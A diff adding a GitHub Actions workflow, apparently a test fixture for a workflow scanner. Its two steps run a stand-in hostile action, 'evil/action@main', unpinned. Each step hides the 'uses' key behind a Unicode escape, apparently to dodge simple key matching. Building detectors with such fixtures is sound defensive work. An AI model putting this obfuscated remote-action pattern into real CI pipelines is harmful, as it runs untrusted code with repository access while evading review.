@@ -1,0 +1,9 @@
+on: push
+permissions:
+  contents: read
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    steps:
+      - "\u0075ses": evil/action@main
+      - { "\u0075ses": evil/action@main }
